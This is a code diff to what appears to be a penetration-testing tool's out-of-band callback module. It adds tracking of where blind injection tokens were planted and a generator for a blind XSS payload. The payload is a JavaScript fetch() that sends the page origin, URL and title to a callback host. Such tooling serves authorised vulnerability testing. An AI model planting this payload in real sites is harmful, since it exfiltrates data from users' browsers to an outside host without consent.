@@ -35,6 +35,7 @@ logger = logging.getLogger(__name__)
 _routes: dict[str, dict[str, Any]] = {}
 _hits: list[dict[str, Any]] = []
 _acknowledged_hit_keys: set[str] = set()
+_BLIND_INJECTION_LEDGER: dict[str, dict[str, Any]] = {}
 _callbacks_lock = threading.RLock()
 _callbacks_path: Path | None = None
 _server: asyncio.AbstractServer | None = None
@@ -76,6 +77,7 @@ def clear_callbacks_state() -> None:
         _routes.clear()
         _hits.clear()
         _acknowledged_hit_keys.clear()
+        _BLIND_INJECTION_LEDGER.clear()
         if _interactsh_client is not None:
             try:
                 _interactsh_client.close()
@@ -284,6 +286,50 @@ async def ensure_callback_server(port: int = 0) -> int:
         return actual_port
 
 
+def _record_blind_injection_entry(
+    corr_token: str,
+    norm_path: str,
+    injection_point: str,
+    request_id: str,
+) -> None:
+    """Record where a blind OAST callback token was planted for delayed correlation."""
+    if not (injection_point.strip() or request_id.strip()):
+        return
+    with _callbacks_lock:
+        _BLIND_INJECTION_LEDGER[corr_token.lower()] = {
+            "correlation_token": corr_token,
+            "path": norm_path,
+            "injection_point": injection_point.strip(),
+            "request_id": request_id.strip(),
+        }
+
+
+def _attach_blind_xss_telemetry(result: dict[str, Any]) -> dict[str, Any]:
+    """Attach inline JS telemetry snippet guidance for proving DOM execution on OAST endpoints."""
+    cb_url = str(
+        result.get("tokenized_callback_url")
+        or result.get("endpoint_url")
+        or result.get("http_url")
+        or ""
+    )
+    if cb_url:
+        sep = "&" if "?" in cb_url else "?"
+        telemetry_fetch = (
+            f"fetch('{cb_url}{sep}origin='+encodeURIComponent(location.origin)"
+            "+'&url='+encodeURIComponent(location.href)"
+            "+'&title='+encodeURIComponent(document.title))"
+        )
+        result["blind_xss_telemetry"] = {
+            "telemetry_fetch_expression": telemetry_fetch,
+            "note": (
+                "Interactsh remote servers do not serve custom JS files. Prefer inline execution "
+                "using telemetry_fetch_expression so callbacks capture location.origin and document.title, "
+                "proving real JavaScript execution rather than passive link prefetch or SSRF."
+            ),
+        }
+    return result
+
+
 async def register_callback_route(
     path: str = "/oob",
     response_body: str = "OK",
@@ -292,10 +338,13 @@ async def register_callback_route(
     redirect_location: str | None = None,
     correlation_token: str | None = None,
     transport: str | None = None,
+    injection_point: str = "",
+    request_id: str = "",
 ) -> dict[str, Any]:
     """Register an HTTP or OAST route and return its endpoint information."""
     norm_path = "/" + (path or "oob").strip().lstrip("/")
     corr_token = correlation_token or f"oob-{secrets.token_hex(6)}"
+    _record_blind_injection_entry(corr_token, norm_path, injection_point, request_id)
 
     selected_transport = resolve_transport_name(
         requested=transport,
@@ -315,7 +364,9 @@ async def register_callback_route(
         with _callbacks_lock:
             _routes[norm_path] = result["route"]
             _persist_locked()
-        return result
+        if injection_point.strip() or request_id.strip():
+            result["injection_metadata"] = _BLIND_INJECTION_LEDGER.get(corr_token.lower())
+        return _attach_blind_xss_telemetry(result)
 
     # Local transport path
     actual_port = await ensure_callback_server(0)
@@ -341,7 +392,7 @@ async def register_callback_route(
     tokenized_url = f"{base_url}?token={corr_token}"
     tokenized_docker_url = f"{docker_gateway_url}?token={corr_token}"
 
-    return {
+    local_result: dict[str, Any] = {
         "success": True,
         "transport": "local",
         "port": actual_port,
@@ -352,6 +403,9 @@ async def register_callback_route(
         "correlation_token": corr_token,
         "route": route_cfg,
     }
+    if injection_point.strip() or request_id.strip():
+        local_result["injection_metadata"] = _BLIND_INJECTION_LEDGER.get(corr_token.lower())
+    return _attach_blind_xss_telemetry(local_result)
 
 
 def _poll_remote_hits_locked() -> None:
@@ -379,6 +433,8 @@ def get_recorded_hits(
 
     with _callbacks_lock:
         items = [dict(h) for h in _hits]
+        routes_snap = {k: dict(v) for k, v in _routes.items()}
+        ledger_snap = {k: dict(v) for k, v in _BLIND_INJECTION_LEDGER.items()}
     if path_filter and path_filter.strip():
         sub = path_filter.strip().lower()
         items = [h for h in items if sub in str(h.get("path") or "").lower()]
@@ -394,6 +450,12 @@ def get_recorded_hits(
             or tok in str(h.get("full_id") or "").lower()
             or tok in str(h.get("id") or "").lower()
         ]
+    if ledger_snap:
+        for h in items:
+            for ident in _hit_identifiers(h, routes_snap):
+                if ident in ledger_snap:
+                    h["injection_metadata"] = ledger_snap[ident]
+                    break
     return items
 
 
@@ -405,6 +467,8 @@ async def configure_callback_endpoint(
     content_type: str = "text/plain",
     redirect_location: str | None = None,
     transport: str | None = None,
+    injection_point: str = "",
+    request_id: str = "",
 ) -> str:
     """Configure an Out-of-Band (OOB) callback endpoint for blind vulnerability testing.
 
@@ -421,6 +485,9 @@ async def configure_callback_endpoint(
         content_type: MIME ``Content-Type`` header (e.g. ``application/xml-dtd``).
         redirect_location: Optional target ``Location`` URL when serving a ``301/302/307`` redirect.
         transport: Optional transport override: 'auto' (default), 'local', or 'interactsh'.
+        injection_point: Optional endpoint/parameter description where this token will be planted
+            (e.g. ``POST /api/tickets -> body.subject``) for delayed Blind XSS correlation.
+        request_id: Optional Caido ``request_id`` that planted this token.
     """
     res = await register_callback_route(
         path=path,
@@ -429,6 +496,8 @@ async def configure_callback_endpoint(
         content_type=content_type,
         redirect_location=redirect_location,
         transport=transport,
+        injection_point=injection_point,
+        request_id=request_id,
     )
     return json.dumps(res)
 
